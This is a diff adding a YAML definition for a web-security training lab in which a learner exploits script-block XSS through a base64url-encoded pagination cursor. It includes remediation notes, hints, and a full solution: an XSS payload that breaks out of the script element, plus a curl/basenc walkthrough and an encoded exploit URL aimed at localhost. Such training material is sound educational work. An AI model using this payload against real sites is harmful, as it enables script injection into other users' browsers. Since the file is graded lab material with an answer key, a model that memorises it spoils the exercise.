@@ -1,0 +1,93 @@
+id: rest-activity-cursor
+order: 38
+title: Script-block XSS through an encoded pagination cursor
+category: rest-api
+technique: context
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: advanced
+summary: The Activity page opens at a pagination cursor issued by the REST API and hands the decoded cursor to its script.
+description: |
+  `GET /api/v2/activity` pages through workspace activity with an opaque `next_cursor`. The **Activity** page
+  (`/activity?cursor=…`) accepts the same cursors, so a link can open at an older position. Work out what a
+  cursor is made of, and how the page uses what it decodes.
+
+  Make script run in **Priya Shah**'s browser with a link to the Activity page. Send it with *Deliver link to victim*.
+application:
+  feature: Activity — paging with API cursors
+  route: /activity?cursor=
+  method: GET /activity?cursor=
+vulnerable_input:
+  source: URL query parameter (a base64url-encoded JSON cursor)
+  name: cursor (decoded field "before")
+output_context: Single-quoted JavaScript string inside an inline <script> element
+sink: "feedStateScript() in routes/activity.js — <script>window.activityFeed = { before: '…' }</script>"
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-116
+      name: Improper Encoding or Escaping of Output
+learning_objectives:
+  - Recognise and decode an opaque API token (base64url JSON), change it and encode it again.
+  - Understand that escaping for JavaScript is not enough inside an HTML <script> element.
+  - Treat client-held tokens from your own API as untrusted input.
+prerequisites:
+  - Completed "XSS in a JavaScript template literal (message composer prefill)".
+  - Completed "Server-side rendering state injection in integration reviews".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya's browser shows /activity from the link you sent her.
+  marker: dialog
+  delivery: url
+  victim: priya.shah
+  url_pattern: ^/activity$
+  route_pattern: ^/activity$
+  victim_steps:
+    - login: victim
+    - goto: '{{deliveredUrl}}'
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-activity-cursor).
+  control_api: 'POST /control/activate {"labId": "rest-activity-cursor", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/routes/activity.js
+  region: lab:rest-activity-cursor
+  vulnerable: The decoded cursor fields are escaped for a JavaScript string (backslash, quote, newline) and placed in an inline script.
+  secure: The cursor fields must match the shapes the API issues (an ISO time and a known team), and the state is serialised with jsonForScript(), which escapes <, > and &.
+  secure_reference: services/app/src/routes/activity.js (#region lab:rest-activity-cursor, secure branch)
+  data_flow:
+    - 'Source: /activity?cursor=<base64url of {"v":1,"before":"…","team":null}>'
+    - 'Transfer: decodeCursor() → state.before'
+    - 'Sink: <script>window.activityFeed = { before: ''${jsString(before)}'', … };</script>'
+    - 'Execution: the HTML parser ends the script at </script>; the rest of the value is parsed as HTML'
+  root_cause: >-
+    The cursor was trusted because the API issued it, but the client holds it and can change it. The value was
+    then escaped for the JavaScript parser only, while the HTML parser decides first where the script ends.
+  remediation: >-
+    Validate decoded tokens against the shapes you issue (or sign them), and put data into inline scripts with
+    an HTML-safe JSON encoder, or into a <script type="application/json"> block read with JSON.parse.
+hints:
+  - Page through GET /api/v2/activity and look at next_cursor. Which alphabet is it written in?
+  - Decode it (base64url) and change a field. Does the Activity page accept your cursor? Where does the value appear in the page source?
+  - A quote is escaped. What else ends a script element?
+solution:
+  payload: '</script><img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. `curl -H "Authorization: Bearer $KEY" "http://localhost:8280/api/v2/activity?limit=2"` returns a
+       `next_cursor` such as `eyJ2IjoxLCJiZWZvcmUiOiIyMDI2LTExLTI3VDA5OjMwOjAwWiIsInRlYW0iOm51bGx9`.
+    2. Decode it: `echo '<cursor>' | basenc --base64url -d` (add `=` padding if needed) →
+       `{"v":1,"before":"2026-11-27T09:30:00Z","team":null}`.
+    3. Open `/activity?cursor=<cursor>` and view the source: `window.activityFeed = { before: '2026-11-27T09:30:00Z', … }`.
+       A `'` in `before` comes back as `\'`.
+    4. Encode a cursor whose `before` ends the script element:
+       `printf '%s' '{"v":1,"before":"</script><img src=x onerror=alert(document.domain)>","team":null}' | basenc --base64url | tr -d '=\n'`
+       → `eyJ2IjoxLCJiZWZvcmUiOiI8L3NjcmlwdD48aW1nIHNyYz14IG9uZXJyb3I9YWxlcnQoZG9jdW1lbnQuZG9tYWluKT4iLCJ0ZWFtIjpudWxsfQ`.
+    5. Deliver `http://localhost:8280/activity?cursor=eyJ2IjoxLCJiZWZvcmUiOiI8L3NjcmlwdD48aW1nIHNyYz14IG9uZXJyb3I9YWxlcnQoZG9jdW1lbnQuZG9tYWluKT4iLCJ0ZWFtIjpudWxsfQ`.
+regression:
+  deliver: /activity?cursor=eyJ2IjoxLCJiZWZvcmUiOiI8L3NjcmlwdD48aW1nIHNyYz14IG9uZXJyb3I9YWxlcnQoZG9jdW1lbnQuZG9tYWluKT4iLCJ0ZWFtIjpudWxsfQ
